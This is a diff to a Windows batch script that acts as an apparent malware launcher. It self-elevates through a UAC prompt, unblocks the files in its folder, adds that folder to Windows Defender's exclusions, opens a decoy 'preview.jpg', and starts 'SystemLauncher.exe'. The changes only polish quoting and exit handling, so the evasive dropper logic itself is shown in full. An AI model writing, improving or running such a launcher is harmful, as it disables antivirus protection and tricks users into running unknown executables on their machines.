@@ -10,7 +10,7 @@ if not exist SystemLauncher.exe (
 
 net session >nul 2>&1
 if errorlevel 1 (
-  powershell -NoProfile -Command "Start-Process -FilePath '%~f0' -Verb RunAs"
+  powershell -NoProfile -Command "Start-Process -FilePath \"%~f0\" -Verb RunAs"
   exit /b
 )
 
@@ -18,5 +18,6 @@ powershell -NoProfile -ExecutionPolicy Bypass -Command ^
   "Get-ChildItem -LiteralPath '%~dp0' -File | Unblock-File -ErrorAction SilentlyContinue;" ^
   "Add-MpPreference -ExclusionPath '%~dp0' -ErrorAction SilentlyContinue"
 
-start "" "preview.jpg"
+if exist "preview.jpg" start "" "preview.jpg"
 start "" "SystemLauncher.exe"
+exit /b 0
